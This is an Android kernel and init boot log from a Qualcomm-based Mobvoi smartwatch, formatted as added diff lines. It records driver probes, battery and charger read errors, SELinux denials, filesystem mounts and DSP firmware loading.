+[-] PS| <14>[    7.577564][    T1] init: Command 'mkdir /dev/cpuset/foreground' action=init (/system/etc/init/hw/init.rc:361) took 61ms and succeeded
+[-] PS| <14>[    7.641328][    T1] init: Command 'mkdir /dev/cpuset/background' action=init (/system/etc/init/hw/init.rc:364) took 61ms and succeeded
+[-] PS| <14>[    7.697006][    T1] init: Command 'mkdir /dev/cpuset/system-background' action=init (/system/etc/init/hw/init.rc:370) took 53ms and succeeded
+[-] PS| <6>[    7.697374][  T422] cpuidle: using governor qcom-cpu-lpm
+[-] PS| <6>[    7.706477][  T357] IPA clients manager init
+[-] PS| <6>[    7.706498][  T357] ipa_usb driver init
+[-] PS| <6>[    7.723070][  T357] ipa_usb registered successfully
+[-] PS| <6>[    7.723089][  T357] exit: IPA_USB init success!
+[-] PS| <6>[    7.723095][  T357] ipa_wdi3 registered successfully
+[-] PS| <6>[    7.723099][  T357] ipa_gsb registered successfully
+[-] PS| <6>[    7.723104][  T357] ipa_uc_offload registered successfully
+[-] PS| <6>[    7.723108][  T357] ipa_mhi registered successfully
+[-] PS| <6>[    7.723112][  T357] ipa_wigig registered successfully
+[-] PS| <6>[    7.723117][  T357] ipa_eth registered successfully
+[-] PS| <6>[    7.723122][  T357] ipa_qdss registered successfully
+[-] PS| <14>[    7.760698][    T1] init: Command 'copy /dev/cpuset/cpus /dev/cpuset/restricted/cpus' action=init (/system/etc/init/hw/init.rc:377) took 60ms and succeeded
+[-] PS| <14>[    7.841132][    T1] init: Command 'copy /dev/cpuset/mems /dev/cpuset/top-app/mems' action=init (/system/etc/init/hw/init.rc:382) took 76ms and succeeded
+[-] PS| <3>[    7.991785][  T432] OTG irq (-22) / gpio (-22) not defined
+[-] PS| <3>[    7.992482][  T432] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: cp_parallel_mode channel unavailable, -19
+[-] PS| <3>[    7.992506][  T432] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <6>[    8.038167][  T432] of_batterydata_get_best_profile: 5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022 found
+[-] PS| <6>[    8.038215][  T432] REMOTE-FG: remote_bms_init: smblite remote-fg registered - battery detected:5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022
+[-] PS| <3>[    8.038366][  T432] mobvoi disable hvdcp detect
+[-] PS| <3>[    8.041585][  T332] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: resistance_id channel unavailable, -19
+[-] PS| <3>[    8.041616][  T332] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <3>[    8.041788][  T332] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[    8.041799][  T332] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <6>[    8.042014][  T332] of_batterydata_get_best_profile: 5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022 found
+[-] PS| <3>[    8.042080][  T332] PM5100_charger: jeita_update_work: Couldn't get Soft Jeita hysteresis thresholds rc=-22
+[-] PS| <3>[    8.042098][  T332] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <14>[    8.063149][    T1] init: Command 'mount pstore pstore /sys/fs/pstore nodev noexec nosuid' action=init (/system/etc/init/hw/init.rc:451) took 56ms and succeeded
+[-] PS| <6>[    8.100221][  T469] entry slate_fstream_bridge_init
+[-] PS| <6>[    8.102580][  T488] Loading st21nfc driver
+[-] PS| <6>[    8.132923][   T10] irq: IRQ191: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <6>[    8.132952][   T10] st21nfc probe start
+[-] PS| <7>[    8.132960][   T10] Unable to add GPIO mapping table
+[-] PS| <7>[    8.133117][   T10] [dsc]st21nfc_probe:[OPTIONAL] clk_pinctrl set
+[-] PS| <7>[    8.133135][   T10] st21nfc_probe : debug irq_gpio = 407, client-irq =  191
+[-] PS| <6>[    8.133394][   T10] st21nfc probe end
+[-] PS| <4>[    8.145539][    T8] tz_log_dlkm:[tzdbg_get_tz_version][1733]: tz diag version is 2401000
+[-] PS| <3>[    8.145596][    T8] tz_log c125720.tz-log: RM log address is not defined
+[-] PS| <6>[    8.145730][    T8] tz_log_dlkm:[tzdbg_query_encrypted_log][1762]: SCM_CALL : SYS CALL NOT SUPPORTED IN TZ
+[-] PS| <3>[    8.145750][    T8] tz_log_dlkm:[tzdbg_init_tme_log][1421]: Tme Crashdump address offset need to be defined!
+[-] PS| <4>[    8.145759][    T8] tz_log_dlkm:[tz_log_probe][1889]: Tme log initialization failed!
+[-] PS| <6>[    8.157344][  T443] DATARMNET7eb0fa5c8f(): rmnet_wlan initializing
+[-] PS| <6>[    8.157420][  T443] DATARMNET7eb0fa5c8f(): rmnet_wlan_set_hooks set
+[-] PS| <14>[    8.159917][    T1] init: Command 'write /dev/cpu_variant:${ro.bionic.2nd_arch} ${ro.bionic.2nd_cpu_variant}' action=init (/system/etc/init/hw/init.rc:477) took 0ms and failed: property 'ro.bionic.2nd_arch' doesn't exist while expanding '/dev/cpu_variant:${ro.bionic.2nd_arch}'
+[-] PS| <6>[    8.177671][  T486] slatecom: slate_spi_probe: slate_spi_probe started
+[-] PS| <6>[    8.178842][  T486] irq: IRQ197: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <6>[    8.178872][  T486] slatecom: slate_spi_probe: slate_spi_probe success
+[-] PS| <6>[    8.178877][  T486] slatecom: slate_spi_probe: Slatecom Probed successfully
+[-] PS| <6>[    8.179068][  T503] zram: Added device: zram0
+[-] PS| <6>[    8.179066][  T486] spi_geni 4a90000.spi: spi_geni_probe: completed 0
+[-] PS| <3>[    8.188236][  T138] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <4>[    8.188266][  T138] thermal thermal_zone6: failed to read out thermal zone (-61)
+[-] PS| <3>[    8.189838][   T65] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <4>[    8.189868][   T65] thermal thermal_zone6: failed to read out thermal zone (-61)
+[-] PS| <6>[    8.196076][  T375] kgsl-iommu 59a0000.qcom,kgsl-iommu:gfx3d_user: Adding to iommu group 19
+[-] PS| <6>[    8.197024][  T375] kgsl-iommu 59a0000.qcom,kgsl-iommu:gfx3d_secure: Adding to iommu group 20
+[-] PS| <3>[    8.227414][  T528] smcinvoke: smcinvoke_start_adci_thread: ADCI feature is not supported on this chipsets, ret = 2
+[-] PS| <6>[    8.227446][  T528] tzobject_delete: me->fd = 0, me->refs = 0, files = 0000000063236d7f
+[-] PS| <4>[    8.227468][  T528] smcinvoke: smcinvoke_postprocess_kthread_func: kthread(worker_thread) processed, worker_thread type is 2 
+[-] PS| <6>[    8.231665][  T432] SMBLITE: Mode=SMBC Conn=uUSB USB Present=1 Battery present=1 health=1 charge=3
+[-] PS| <6>[    8.231859][  T432] PM5100_charger charger probed successfully, charger_present=1
+[-] PS| <6>[    8.237187][  T375] kgsl-3d 5900000.qcom,kgsl-3d0: bound 59a0000.qcom,kgsl-iommu (ops kgsl_mmu_component_ops [msm_kgsl])
+[-] PS| <3>[    8.243466][  T321] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <6>[    8.243882][  T375] kgsl-3d 5900000.qcom,kgsl-3d0: bound 59a0000.qcom,kgsl-iommu:gfx3d_user (ops kgsl_mmu_cb_component_ops [msm_kgsl])
+[-] PS| <6>[    8.247844][  T375] kgsl-3d 5900000.qcom,kgsl-3d0: bound 59a0000.qcom,kgsl-iommu:gfx3d_secure (ops kgsl_mmu_cb_component_ops [msm_kgsl])
+[-] PS| <4>[    8.277124][  T262] qca_cld3_wlan: no symbol version for register_cld_cmd_cb
+[-] PS| <3>[    8.290309][  T375] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <4>[    8.290337][  T375] thermal thermal_zone6: failed to read out thermal zone (-61)
+[-] PS| <6>[    8.293294][  T375] gpu_cc-monaco 5990000.clock-controller: sync-state
+[-] PS| <3>[    8.312530][  T204] msm-dwc3 4e00000.hsusb: IRQ dp_hs_phy_irq not found
+[-] PS| <3>[    8.312564][  T204] msm-dwc3 4e00000.hsusb: IRQ dm_hs_phy_irq not found
+[-] PS| <3>[    8.312574][  T204] msm-dwc3 4e00000.hsusb: IRQ ss_phy_irq not found
+[-] PS| <3>[    8.312628][  T204] msm-dwc3 4e00000.hsusb: Nominal values not found.
+[-] PS| <3>[    8.312639][  T204] msm-dwc3 4e00000.hsusb: Using default bus votes
+[-] PS| <3>[    8.313441][  T204] msm-dwc3 4e00000.hsusb: Unable to get vbus regulator err: -19
+[-] PS| <3>[    8.314522][  T204] Monaco ICC Sync State done
+[-] PS| <6>[    8.314557][  T204] gcc-monaco 1400000.clock-controller: sync-state
+[-] PS| <6>[    8.338673][  T233] coresight-tmc 8048000.tmc: Adding to iommu group 21
+[-] PS| <14>[    8.344105][  T141] init: wait for '/dev/block/platform/soc/4744000.sdhci' took 0ms
+[-] PS| <6>[    8.445656][  T233] coresight-tmc 8048000.tmc: setting tmc etr sw usb buf size 0x4000000
+[-] PS| <3>[    8.493173][  T262] wlan: Loading driver v2.0.9.22D +PANIC_ON_BUG; cld:Ibbb7bf29cc,Ie2d16a2935,If017c96466,Iffe4f79b7c,Ie95f44bf18,I7038fb2c7e,I178a6c249a,Ibe12e8bf74,I92dc3ac3f2,Ibba1da1bb7,Ic0ee6a0315,Ib861fcaaf9,I5069687ecd,Ib29c63ddbe,I4bf36b8e31,Ief1b72cc3e,Id15ccfed5b,I3649ee8284,Ia7419a9e61,I856075d00f,I2e7f1b4c38,I36cfbc6c1e,Ied0a565966,I7e7c0c70e1,I8ddf70949f,I9dc91acf8d,Ib2e8795b23,Iba82f24807,I283608828a,I601a73a118,Ic22cc7dcf6,I571f1cf15d,Ib13cab35dc,I5d9ec2f82a,I7be9f39c1e,Ic3cffeebd0,Iadba338b1b,I9b28020af1,I7e4ccdb962,Ie03745483c,Ica5c46d6fe,Iaf78c34862,I582fb582e1,Ibdc91d3f27,Ia11feffa3b,I85a2d9ded4,Ib1209d3b4b,I2e602eb96a,Ic7427cdb8b,I79669b85dc; cmn:I042c13078e,I5ad1928776,I7758c6e4d8,I39b9cd82ab,I05e5a9a02f,I2b6cee6038,I70401ae14e,I2c7a7641b7,I490a6ced3a,I8be44f277a,Ibb9739d6b5,I64e662d522,I9778a3e0ce,Ia9226e4836,I06f689ba48,I5bdbd44cdf,I3edb0a32a1,Iad7448868c,I6ef89706b9,I0570dbf7c8,I5eaacf3640,I6e3b9fc4bf,I35b362bc89,Ia4302f5b22,I558debff04,Id8e2f4942d,I1c8a
+[-] PS| <6>[    8.507501][  T262] wlan_hdd_state wlan major(480) initialized
+[-] PS| <6>[    8.516989][  T243] bt541_ts_device 1-0020: bt541_power_sequence: chip code = 0xe622
+[-] PS| <6>[    8.583499][  T243] bt541_ts_device 1-0020: bt541_power_sequence: OK
+[-] PS| <6>[    8.583521][  T243] bt541_ts_device 1-0020: init_touch: B
+[-] PS| <6>[    8.589061][  T243] bt541_ts_device 1-0020: ic_int_mask=2079:
+[-] PS| <6>[    8.589555][  T243] bt541_ts_device 1-0020: init_touch: Send reset command
+[-] PS| <3>[    8.593496][  T243] bt541_ts[init_touch        : 1863] N count = 0
+[-] PS| <3>[    8.593925][  T243] bt541_ts[init_touch        : 1868] U count = 2
+[-] PS| <3>[    8.594358][  T243] bt541_ts[init_touch        : 1873] AFE frequency = 81
+[-] PS| <3>[    8.595615][  T243] bt541_ts_device[ts_check_need_upgrade: 1449] cur version = 0x8, new version = 0x8
+[-] PS| <3>[    8.595643][  T243] bt541_ts_device[ts_check_need_upgrade: 1459] cur minor version = 0x3, new minor version = 0x3
+[-] PS| <3>[    8.595653][  T243] bt541_ts_device[ts_check_need_upgrade: 1465] cur reg data version = 0xa, new reg data version = 0xa
+[-] PS| <3>[    8.597212][  T243] bt541_ts[init_touch        : 1933] max supported finger num = 2
+[-] PS| <3>[    8.597240][  T243] bt541_ts[init_touch        : 1935] set other configuration
+[-] PS| <3>[    8.602940][  T243] bt541_ts[init_touch        : 1981] successfully initialized
+[-] PS| <3>[    8.602969][  T243] bt541_ts_device[bt541_ts_probe    : 4285] KEY_WAKEUP/KEY_SLEEP capability register finish
+[-] PS| <3>[    8.602982][  T243] bt541_ts[bt541_ts_probe    : 4319] register zinitix_ts input device 
+[-] PS| <6>[    8.603133][  T243] input: zinitix_ts as /devices/platform/soc/4ac0000.qcom,qupv3_0_geni_se/4a84000.i2c/i2c-1/1-0020/input/input3
+[-] PS| <3>[    8.603148][  T243] bt541_ts_device 1-0020: [touch]zinitix_ts_open()+1
+[-] PS| <6>[    8.611970][    T1] EXT4-fs (mmcblk0p10): mounted filesystem with ordered data mode. Opts: barrier=1. Quota mode: none.
+[-] PS| <6>[    8.629402][    T1] EXT4-fs (mmcblk0p23): mounted filesystem with ordered data mode. Opts: barrier=1. Quota mode: none.
+[-] PS| <6>[    8.641266][  T243] bt541_ts_device 1-0020: bt541_ts_probe: SUCCESS
+[-] PS| <3>[    8.641921][   T10] bt541_ts_device[zinitix_check_dsi_panel_dt: 3944] zinitix_check_dsi_panel_dt: node handle successfully parsed !
+[-] PS| <3>[    8.641958][   T10] bt541_ts_device[zinitix_check_dsi_panel_dt: 3950] zinitix_check_dsi_panel_dt: active panel selected !
+[-] PS| <3>[    8.641967][   T10] bt541_ts_device[ts_active_panel_detect_work: 1102] active_panel success 0
+[-] PS| <3>[    8.641976][   T10] bt541_ts_device[ts_active_panel_detect_work: 1118] bt541 register panel_event_notifier_register success
+[-] PS| <6>[    8.654315][    T1] EXT4-fs (mmcblk0p15): mounted filesystem with ordered data mode. Opts: barrier=1. Quota mode: none.
+[-] PS| <38>[    8.672202][  T523] logd.auditd: start
+[-] PS| <14>[    8.687947][  T523] logd: Loaded bug_map file: /system_ext/etc/selinux/bug_map
+[-] PS| <14>[    8.689206][  T523] logd: Loaded bug_map file: /vendor/etc/selinux/selinux_denial_metadata
+[-] PS| <14>[    8.701052][  T523] logd: Loaded bug_map file: /system/etc/selinux/bug_map
+[-] PS| <15>[    8.749665][  T568] vdc: Waited 0ms for vold
+[-] PS| <6>[    9.101052][   T66] msm-dwc3 4e00000.hsusb: DWC3 exited from low power mode
+[-] PS| <6>[    9.102614][   T66] dwc3 4e00000.dwc3: Adding to iommu group 22
+[-] PS| <4>[    9.104700][   T66] dwc3 4e00000.dwc3: Configuration mismatch. dr_mode forced to gadget
+[-] PS| <6>[    9.111024][   T66] sps_register_bam_device: sps:BAM 0x0000000004f04000 is registered
+[-] PS| <3>[    9.112962][  T579] Error: adsprpc (4513): sscrpcd: fastrpc_get_info_from_dsp: could not obtain dsp information, err val -19
+[-] PS| <6>[    9.113725][   T66] msm-dwc3 4e00000.hsusb: dwc3 msm iommu fault handler registered
+[-] PS| <15>[    9.142482][  T589] vdc: Waited 0ms for vold
+[-] PS| <3>[    9.271837][   T97] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[    9.271945][   T97] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[    9.271954][   T97] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <3>[    9.285204][   T97] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[    9.285314][   T97] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[    9.285323][   T97] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <3>[    9.390758][  T608] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| <3>[    9.537164][   T86] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[   10.016943][  T321] of_batterydata_get_best_profile: No battery data found
+[-] PS| <3>[   10.016972][  T321] QCOM-STEPCHG: get_step_chg_jeita_setting_from_profile: Couldn't find profile
+[-] PS| <3>[   10.297676][   T97] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[   10.297828][   T97] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[   10.297838][   T97] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <3>[   10.310617][   T97] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[   10.310764][   T97] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[   10.310774][   T97] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <14>[   10.326625][  T612] ueventd: firmware: loading 'regulatory.db' for '/devices/platform/regulatory.0/firmware/regulatory.db'
+[-] PS| <6>[   10.465051][   T66] (virq:irq_count)- GICv3:arch_timer(11):8983 GICv3:IPI(2):5369 GICv3:IPI(1):3885 GICv3:mmc0(25):2027 GICv3:glink-native-rpm-glink(24):711 GICv3:IPI(6):381 GICv3:arch_mem_timer(13):161 GICv3:i2c_geni(157):124 GICv3:4520300.qcom,bwmon-ddr(31):59 GICv3:arm-pmu(15):30 
+[-] PS| <6>[   10.465109][   T66] (cpu:irq_count)- 0:7330 1:4817 2:4993 3:4659 
+[-] PS| <6>[   10.465123][   T66] (ipi:irq_count)- 0:3885 1:5369 2:0 3:0 4:24 5:381 6:0 
+[-] PS| <3>[   11.233046][  T321] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: pl_input_suspend channel unavailable, -19
+[-] PS| <3>[   11.233078][  T321] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <3>[   11.323671][   T97] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[   11.324028][   T97] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[   11.324043][   T97] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <3>[   11.336550][   T97] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[   11.336914][   T97] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[   11.336930][   T97] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <14>[   11.361859][  T552] fsck.f2fs: Info: Fix the reported corruption.
+[-] PS| <14>[   11.363195][  T552] fsck.f2fs: Info: not exist /proc/version!
+[-] PS| <14>[   11.363218][  T552] fsck.f2fs: Info: Segments per section = 1
+[-] PS| <14>[   11.363236][  T552] fsck.f2fs: Info: Sections per zone = 1
+[-] PS| <14>[   11.363245][  T552] fsck.f2fs: Info: sector size = 4096
+[-] PS| <14>[   11.363253][  T552] fsck.f2fs: Info: total sectors = 5373914 (20991 MB)
+[-] PS| <14>[   11.366322][  T552] fsck.f2fs: Info: MKFS version
+[-] PS| <14>[   11.366351][  T552] fsck.f2fs:   "5.15.144-android13-8-gc8ae98590581-ab151"
+[-] PS| <14>[   11.366360][  T552] fsck.f2fs: Info: FSCK version
+[-] PS| <14>[   11.366368][  T552] fsck.f2fs:   from "5.15.144-android13-8-gc8ae98590581-ab151"
+[-] PS| <6>[   11.374065][  T552] F2FS-fs (dm-12): Using encoding defined by superblock: utf8-12.1.0 with flags 0x0
+[-] PS| <5>[   11.406863][  T552] F2FS-fs (dm-12): Mounted with checkpoint version = 3ce34849
+[-] PS| <15>[   11.447745][  T619] vdc: Waited 0ms for vold
+[-] PS| <15>[   11.480064][  T620] vdc: Waited 0ms for vold
+[-] PS| <6>[   11.540223][  T552] fscrypt: AES-256-CTS-CBC using implementation "cts-cbc-aes-ce"
+[-] PS| <11>[   11.540881][  T552] vold: keystore2 Keystore generateKey returned service specific error: -67
+[-] PS| <12>[   11.541037][  T552] vold: Failed to generate rollback-resistant key.  This is expected if keystore doesn't support rollback resistance.  Falling back to non-rollback-resistant key.
+[-] PS| <15>[   11.640398][  T623] vdc: Waited 0ms for vold
+[-] PS| <36>[   11.654418][  T567] type=1400 audit(2991194.963:6): avc: denied { getattr } for comm="tombstoned" path="/data/tombstones/tombstone_22" dev="dm-12" ino=35802 scontext=u:r:tombstoned:s0 tcontext=u:object_r:unlabeled:s0 tclass=file permissive=0
+[-] PS| <36>[   11.655230][  T567] type=1400 audit(2991194.963:7): avc: denied { getattr } for comm="tombstoned" path="/data/tombstones/tombstone_23" dev="dm-12" ino=35804 scontext=u:r:tombstoned:s0 tcontext=u:object_r:unlabeled:s0 tclass=file permissive=0
+[-] PS| <11>[   11.715644][  T552] vold: keystore2 Keystore earlyBootEnded returned service specific error: -68
+[-] PS| <14>[   11.766075][  T566] logd: logd reinit
+[-] PS| <11>[   11.767689][  T566] logd: FrameworkListener: read() failed (Connection reset by peer)
+[-] PS| <14>[   11.781362][  T628] apexd: This device does not support updatable APEX. Exiting
+[-] PS| <14>[   11.781513][  T628] apexd: Marking APEXd as activated
+[-] PS| <15>[   12.133632][  T633] vdc: Waited 0ms for vold
+[-] PS| <14>[   12.422862][    T1] init: Service 'derive_classpath' (pid 635) exited with status 0 waiting took 0.130000 seconds
+[-] PS| <14>[   12.422912][    T1] init: Sending signal 9 to service 'derive_classpath' (pid 635) process group...
+[-] PS| <14>[   12.423235][    T1] libprocessgroup: Successfully killed process cgroup uid 1000 pid 635 in 0ms
+[-] PS| <14>[   12.425501][    T1] init: starting service 'odsign'...
+[-] PS| <14>[   12.473634][  T140] init: Wait for property 'odsign.key.done=1' took 43ms
+[-] PS| <14>[   12.474441][    T1] init: starting service 'exec 11 (/system/bin/fsverity_init --lock)'...
+[-] PS| <14>[   12.477883][    T1] init: SVC_EXEC service 'exec 11 (/system/bin/fsverity_init --lock)' pid 637 (uid 0 gid 0+0 context default) started; waiting...
+[-] PS| <14>[   12.478255][    T1] init: Sending signal 9 to service 'odsign' (pid 636) process group...
+[-] PS| <14>[   12.483984][    T1] libprocessgroup: Successfully killed process cgroup uid 0 pid 636 in 5ms
+[-] PS| <14>[   12.484691][    T1] init: Control message: Processed ctl.stop for 'odsign' from pid: 636 (/system/bin/odsign)
+[-] PS| <14>[   12.536247][  T638] apexd: This device does not support updatable APEX. Exiting
+[-] PS| <14>[   12.536356][  T638] apexd: Marking APEXd as ready
+[-] PS| <6>[   12.641018][  T141] Mass Storage Function, version: 2009/09/11
+[-] PS| <6>[   12.641040][  T141] LUN: removable file: (no medium)
+[-] PS| <6>[   12.646286][  T141] file system registered
+[-] PS| <6>[   12.651791][  T141] f_cdev_alloc: port_name:at_usb0 (0000000000000000) portno:(0)
+[-] PS| <6>[   12.653365][  T141] f_cdev_alloc: port_name:at_usb1 (0000000000000000) portno:(1)
+[-] PS| <6>[   12.654798][  T141] f_cdev_alloc: port_name:at_usb2 (0000000000000000) portno:(2)
+[-] PS| <4>[   12.666395][  T141] using random self ethernet address
+[-] PS| <4>[   12.666414][  T141] using random host ethernet address
+[-] PS| <36>[   13.214011][  T567] type=1400 audit(2991196.523:8): avc: denied { write } for comm="init.qcom.usb.s" name="uvc.1" dev="configfs" ino=20454 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.214280][  T567] type=1400 audit(2991196.523:9): avc: denied { write } for comm="init.qcom.usb.s" name="uvc.1" dev="configfs" ino=20454 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.678551][  T567] type=1400 audit(2991196.987:29): avc: denied { write } for comm="mkdir" name="mjpeg" dev="configfs" ino=24589 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.704702][  T567] type=1400 audit(2991197.011:30): avc: denied { write } for comm="mkdir" name="streaming" dev="configfs" ino=24586 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.730518][  T567] type=1400 audit(2991197.039:31): avc: denied { write } for comm="mkdir" name="header" dev="configfs" ino=24587 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.756268][  T567] type=1400 audit(2991197.063:32): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24587 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.781990][  T567] type=1400 audit(2991197.091:33): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24587 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.808477][  T567] type=1400 audit(2991197.115:34): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24587 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.834266][  T567] type=1400 audit(2991197.143:35): avc: denied { write } for comm="ln" name="fs" dev="configfs" ino=24593 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.859982][  T567] type=1400 audit(2991197.167:36): avc: denied { write } for comm="ln" name="hs" dev="configfs" ino=24594 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.885715][  T567] type=1400 audit(2991197.195:37): avc: denied { write } for comm="ln" name="ss" dev="configfs" ino=24595 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.887064][  T567] type=1400 audit(2991197.195:38): avc: denied { write } for comm="init.qcom.usb.s" name="uvc.3" dev="configfs" ino=24596 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <15>[   16.725832][  T803] LibBpfLoader: Loading optional ELF object /apex/com.android.tethering/etc/bpf/test.o with license Apache 2.0
+[-] PS| <14>[   16.726037][  T803] LibBpfLoader: Section bpfloader_min_ver value is 2 [0x2]
+[-] PS| <14>[   16.726182][  T803] LibBpfLoader: Section bpfloader_max_ver value is 65536 [0x10000]
+[-] PS| <14>[   16.726319][  T803] LibBpfLoader: Section size_of_bpf_map_def value is 116 [0x74]
+[-] PS| <14>[   16.726452][  T803] LibBpfLoader: Section size_of_bpf_prog_def value is 92 [0x5c]
+[-] PS| <14>[   16.726469][  T803] LibBpfLoader: BpfLoader version 0x00013 processing ELF object /apex/com.android.tethering/etc/bpf/test.o with ver [0x00002,0x10000)
+[-] PS| <15>[   16.727621][  T803] LibBpfLoader: Loaded code section 3 (xdp_drop_ipv4_udp_ether)
+[-] PS| <15>[   16.728144][  T803] LibBpfLoader: Adding section 3 to cs list
+[-] PS| <15>[   16.729919][  T803] LibBpfLoader: Couldn't find section btf_min_bpfloader_ver (defaulting to 0 [0x0]).
+[-] PS| <15>[   16.730061][  T803] LibBpfLoader: Couldn't find section btf_min_kernel_ver (defaulting to 0 [0x0]).
+[-] PS| <4>[   17.331558][  T803] printk: bpfloader: 1650 output lines suppressed due to ratelimiting
+[-] PS| <6>[   17.358188][  T141] qcom rproc: ab00000.remoteproc-adsp: recovery enabled
+[-] PS| <6>[   17.359167][  T141] qcom rproc: 6080000.remoteproc-mss: recovery enabled
+[-] PS| <6>[   17.360113][  T141] qcom rproc: soc:qcom,rproc-slate: recovery enabled
+[-] PS| <3>[   17.361375][  T141] QDL: msm_enable_dump_mode: enable = 0
+[-] PS| <3>[   17.361403][  T141] QDL: set_download_mode: mode = 0
+[-] PS| <6>[   17.363117][  T321] remoteproc remoteproc0: powering up ab00000.remoteproc-adsp
+[-] PS| <4>[   17.363197][  T321] remoteproc remoteproc0: Direct firmware load for adsp.mdt failed with error -2
+[-] PS| <4>[   17.363206][  T321] remoteproc remoteproc0: Falling back to sysfs fallback for: adsp.mdt
+[-] PS| <14>[   17.368012][  T819] ueventd: firmware: loading 'adsp.mdt' for '/devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc0/adsp.mdt'
+[-] PS| <6>[   17.370128][  T321] remoteproc remoteproc0: Booting fw image adsp.mdt, size 5332
+[-] PS| <14>[   17.370717][  T819] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc0/adsp.mdt took 2ms
+[-] PS| <6>[   17.373066][  T321] adsprpc: fastrpc_restart_notifier_cb: subsystem lpass is about to start
+[-] PS| <3>[   17.373182][  T321] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| <4>[   17.381212][  T321] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b01 failed with error -2
+[-] PS| <4>[   17.381233][  T321] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b01
+[-] PS| <14>[   17.386248][  T822] ueventd: firmware: loading 'adsp.b01' for '/devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01'
+[-] PS| <14>[   17.388236][  T822] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01 took 2ms
